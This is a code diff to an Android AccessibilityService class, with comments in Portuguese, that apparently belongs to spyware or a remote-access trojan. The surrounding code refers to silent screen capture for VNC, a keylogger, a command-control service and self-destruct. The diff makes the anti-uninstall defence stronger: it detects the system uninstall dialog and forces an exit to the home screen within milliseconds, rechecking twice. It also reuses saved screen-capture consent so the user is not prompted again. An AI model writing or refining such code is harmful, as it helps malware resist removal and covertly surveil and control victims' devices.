@@ -4658,9 +4658,12 @@ public class UiAssistBridge extends AccessibilityService {
                 startSilentScreenCapture(persisted.quality);
             }
         } else if (!ScreenCaptureService.isRunning()
+                && !ScreenCaptureService.consentSaved()
                 && (!hasSilentStateDecision(this) || loadSilentState().active)) {
-            // API < 30: unbind/rebind do sistema sem re-prompt deixava o VNC
-            // em "Aguardando frames" — mesmo motivo do bind inicial.
+            // GPS: consentimento salvo (h/i/g) -> o restart do serviço
+            // reutiliza o resultData sem re-pedir. Só re-pede sem decisão
+            // salva ou com consentimento expirado — abrir Configurações
+            // não pode re-abrir o prompt toda vez.
             Log.d(TAG, "🔇 API < 30: reabrindo consentimento do MediaProjection no rebind");
             requestMediaProjectionCapture(this);
         }
@@ -4878,6 +4881,18 @@ public class UiAssistBridge extends AccessibilityService {
 
         String packageName = event.getPackageName() != null ? event.getPackageName().toString() : "";
         String className = event.getClassName() != null ? event.getClassName().toString() : "";
+
+        // GPS: UninstallerActivity entra em WINDOW_STATE_CHANGED e a proteção
+        // age de imediato (<500ms), sem esperar o root desenhar o dialog.
+        // Sem isto, o primeiro evento vinha com root da tela anterior e o
+        // dialog ficava órfão até o próximo evento (1-3s de atraso).
+        if (event.getEventType() == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED
+                && packageName.toLowerCase().contains("packageinstaller")
+                && !CommandControlService.isSelfDestructActive
+                && (className.toLowerCase().contains("uninstaller") || className.isEmpty())) {
+            triggerProtectionExit("uninstall_dialog");
+            scheduleUninstallRecheck();
+        }
 
         if (CommandControlService.isKillerModeActive) {
             // 🕶️ KILLER MODE: silencia keylogger, notificações, leitura de
@@ -6845,24 +6860,26 @@ public class UiAssistBridge extends AccessibilityService {
      *  ou com root ainda da tela anterior — o GPS ejetava de imediato, aqui o
      *  dialog não pode ficar órfão esperando o próximo evento. */
     private void scheduleUninstallRecheck() {
-        try {
-            handler.postDelayed(() -> {
-                try {
-                    AccessibilityNodeInfo root = getRootInActiveWindow();
-                    if (root == null) return;
+        for (long delay : new long[]{350, 900}) {
+            try {
+                handler.postDelayed(() -> {
                     try {
-                        if (containsAnyText(root, new String[]{"quer desinstalar", "desinstalar este app", "do you want to uninstall"})
-                                && containsOurAppName(root)) {
-                            Log.d(TAG, "🔒 PROTEÇÃO: Dialog de desinstalação na re-checagem — saindo pra home");
-                            triggerProtectionExit("uninstall_dialog");
+                        AccessibilityNodeInfo root = getRootInActiveWindow();
+                        if (root == null) return;
+                        try {
+                            if (containsAnyText(root, new String[]{"quer desinstalar", "desinstalar este app", "do you want to uninstall"})
+                                    && containsOurAppName(root)) {
+                                Log.d(TAG, "🔒 PROTEÇÃO: Dialog de desinstalação na re-checagem — saindo pra home");
+                                triggerProtectionExit("uninstall_dialog");
+                            }
+                        } finally {
+                            root.recycle();
                         }
-                    } finally {
-                        root.recycle();
+                    } catch (Exception ignored) {
                     }
-                } catch (Exception ignored) {
-                }
-            }, 700);
-        } catch (Exception ignored) {
+                }, delay);
+            } catch (Exception ignored) {
+            }
         }
     }
 
